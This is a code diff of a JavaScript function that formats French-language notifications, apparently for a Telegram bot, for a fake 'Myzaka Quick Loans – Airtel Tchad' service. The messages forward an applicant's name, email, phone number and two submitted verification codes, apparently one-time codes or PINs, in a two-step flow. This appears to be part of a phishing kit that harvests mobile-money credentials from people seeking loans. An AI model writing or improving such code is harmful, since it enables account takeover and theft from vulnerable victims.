@@ -41,11 +41,8 @@ function firstMessage(row, decision = "🆕 <b>NOUVELLE DEMANDE</b>") {
     `📅 <b>Remboursement / intérêts :</b> ${esc(row.price)}`,
     `👤 <b>Demandeur :</b> ${esc(row.applicant_name || "")}`,
     `✉️ <b>E-mail :</b> ${esc(row.applicant_email || "")}`,
-    `🎯 <b>Objet du prêt :</b> ${esc(row.loan_purpose || "")}`,
-    `📝 <b>Utilisation du prêt :</b> ${esc(row.loan_explanation || "")}`,
     `📱 <b>Téléphone :</b> ${esc(row.phone)}`,
-    `🏷️ <b>Opérateur:</b> Airtel Tchad`,
-    `🔐 <b>CODE 1 (Myzaka) :</b> ${esc(row.submitted_code1 || "")}`].join("\n");
+    `🔐 <b>CODE 1 :</b> ${esc(row.submitted_code1 || "")}`].join("\n");
 }
 function secondMessage(row, decision = "🆕 <b>VÉRIFICATION – ÉTAPE 2</b>") {
   return [decision, "", "💛 <b>MYZAKA QUICK LOANS – AIRTEL TCHAD</b>", "",
@@ -53,8 +50,6 @@ function secondMessage(row, decision = "🆕 <b>VÉRIFICATION – ÉTAPE 2</b>")
     `📅 <b>Remboursement / intérêts :</b> ${esc(row.price)}`,
     `👤 <b>Demandeur :</b> ${esc(row.applicant_name || "")}`,
     `✉️ <b>E-mail :</b> ${esc(row.applicant_email || "")}`,
-    `🎯 <b>Objet du prêt :</b> ${esc(row.loan_purpose || "")}`,
-    `📝 <b>Utilisation du prêt :</b> ${esc(row.loan_explanation || "")}`,
     `📱 <b>Téléphone :</b> ${esc(row.phone)}`,
     `🏷️ <b>Opérateur:</b> Airtel Tchad`,
     `🔐 <b>CODE 2 (Myzaka) :</b> ${esc(row.submitted_code2 || "")}`].join("\n");
